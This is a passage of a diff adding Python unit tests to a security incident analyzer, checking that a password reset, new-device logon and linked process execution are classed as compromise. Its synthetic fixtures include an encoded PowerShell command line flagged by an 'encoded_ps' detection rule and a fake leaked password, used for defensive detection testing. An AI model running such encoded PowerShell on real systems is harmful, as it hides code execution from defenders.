+        ben = next(e for e in ro["explanations"] if e["kind"] == "benign")
+        comp = next(e for e in ro["explanations"] if e["kind"] == "compromise")
+        self.assertNotEqual(ben["verdict"], "eliminated", f"recovery must stay credible: {ben}")
+        self.assertEqual(comp["observed_effects"], 0, f"novel device alone is NOT an effect: {comp}")
+        # Novel host/address MUST be surfaced as a supporting anomaly!
+        comp_txt = (comp["plain_summary"] + " " + comp["meta_json"]).lower()
+        self.assertIn("laptop99.example", comp_txt, f"novel host must appear as supporting anomaly: {comp}")
+        if beh.get("verdict") == "unknown":
+            self.assertIn("separate them", str(beh.get("lead_line") or "").lower())
+
+    def test_39_1896v_reset_new_device_plus_linked_other_source_execution_is_compromise_v67(self):
+        """18.96 (v + REPORT_VERSION 67): Password reset followed by logon on a new device PLUS an
+        independent execution from another source linked through an eligible Stage C hop MUST lead as
+        compromise with recovery eliminated; REPORT_VERSION >= 67 rejects stored v66."""
+        from voyager import mapper_store
+        from voyager.analyzers import anomalies as anom_mod, incident
+        from voyager.analyzers.auth import store as auth_store
+        from voyager.analyzers.incident import behaviour, workspace
+        from app.services import workbench as wb
+
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        inv = Path(tmp) / "rst_linked"
+        ed = inv / "entities"
+        ed.mkdir(parents=True)
+        (inv / "investigation.json").write_text('{"slug":"rst_linked","name":"Reset Linked"}', encoding="utf-8")
+        (ed / "case.json").write_text('{"seeds":[{"value":"CORP\\\\user_v"}]}', encoding="utf-8")
+        dbp = ed / "mapper.db"
+        con = sqlite3.connect(dbp)
+        con.executescript(mapper_store.SCHEMA)
+        auth_store.create(con)
+        con.executescript(anom_mod.SCHEMA)
+
+        t0 = 1700380000.0
+        rows = [
+            (t0 - 3600.0, "rv_pre", {
+                "t": t0 - 3600.0, "sourcetype": "XmlWinEventLog:Security", "host": "wkstn01.example",
+                "target_host": "wkstn01.example", "kind": "logon", "account": "CORP\\user_v",
+                "target": "CORP", "code": "4624 0x0", "result": "success", "meaning": "logon type 3",
+                "ip": "198.51.100.93", "src_ip": "198.51.100.93", "src_host": "", "os_user": "",
+                "via": "Kerberos", "logon_id": "0x601", "raw": "",
+            }),
+            (t0 + 60.0, "rv_rst", {
+                "t": t0 + 60.0, "sourcetype": "XmlWinEventLog:Security", "host": "dc01.example",
+                "target_host": "dc01.example", "kind": "account", "account": "CORP\\user_v",
+                "target": "CORP", "code": "4724 0x0", "result": "success", "meaning": "password reset",
+                "ip": "", "src_ip": "", "src_host": "", "os_user": "", "via": "", "logon_id": "", "raw": "",
+            }),
+            (t0 + 300.0, "rv_post_new", {
+                "t": t0 + 300.0, "sourcetype": "XmlWinEventLog:Security", "host": "app07.example",
+                "target_host": "app07.example", "kind": "logon", "account": "CORP\\user_v",
+                "target": "CORP", "code": "4624 0x0", "result": "success", "meaning": "logon type 3",
+                "ip": "198.51.100.94", "src_ip": "198.51.100.94", "src_host": "", "os_user": "",
+                "via": "NTLM", "logon_id": "0x602", "raw": "",
+            }),
+        ]
+        blob = zlib.compress("\n".join(json.dumps([t, k, e]) for t, k, e in rows).encode("utf-8"))
+        with con:
+            con.execute("INSERT INTO auth_block (run, tmin, tmax, n, data) VALUES (?, ?, ?, ?, ?)",
+                        ("seeds/01_v/raw/win__sec", t0 - 3600.0, t0 + 300.0, len(rows), blob))
+            con.execute("INSERT INTO anom_run VALUES (?, 'app', 'log')", ("seeds/01_v/raw/app__log",))
+            con.execute("INSERT INTO anom_run VALUES (?, 'win', 'sysmon')", ("seeds/01_v/raw/win__sysmon",))
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"rv_cred", "seeds/01_v/raw/app__log", t0, "app", "log", "wkstn01.example", "leak.secret",
+                 "user=CORP\\user_v password=LinkedPass99! host=wkstn01.example"),
+            )
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"rv_exec", "seeds/01_v/raw/win__sysmon", t0 + 420.0, "win", "sysmon", "app07.example", "win.encoded_ps",
+                 'EventCode=1 User=CORP\\user_v Computer=app07.example Image=powershell.exe CommandLine="powershell -enc SQBFAFgA"'),
+            )
+            con.execute("INSERT INTO pt VALUES (?, '', 4, ?, ?)", ("seeds/01_v/raw/win__sec", t0 - 3600.0, t0 + 300.0))
+            con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/01_v/raw/win__sysmon", t0 + 420.0, t0 + 420.0))
+        con.close()
+
+        res, model, _, _ = incident.prepare(ed)
+        workspace.save(ed, res, model, title="Reset Linked Exec")
+        snap = workspace.read(ed)
+        beh = snap.get("behaviour") or {}
+        self.assertEqual(beh.get("verdict"), "lead", f"linked execution after reset must lead as compromise: {beh}")
+        self.assertEqual((beh.get("lead") or {}).get("kind"), "compromise")
+        self.assertGreaterEqual((beh.get("lead") or {}).get("independent_sources", 0), 2)
+        ro = behaviour.read_behaviour_ro(dbp)
+        ben = next(e for e in ro["explanations"] if e["kind"] == "benign")
+        self.assertEqual(ben["verdict"], "eliminated")
+
+        # REPORT_VERSION >= 67 rejects stored v66
+        self.assertGreaterEqual(incident.REPORT_VERSION, 67)
+        tmp_v66 = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp_v66, True)
+        inv_v66 = Path(tmp_v66) / "v66"
+        ed_v66 = inv_v66 / "entities"
+        ed_v66.mkdir(parents=True)
+        (ed_v66 / "incident_report.html").write_text(
+            '<!doctype html><meta name="voyager-report" content="66"><title>Old</title>' + (" " * 600) + "</html>",
+            encoding="utf-8",
+        )
+        self.assertFalse(wb._report_is_valid_current(inv_v66, incident.REPORT_VERSION))
 
 
 if __name__ == "__main__":
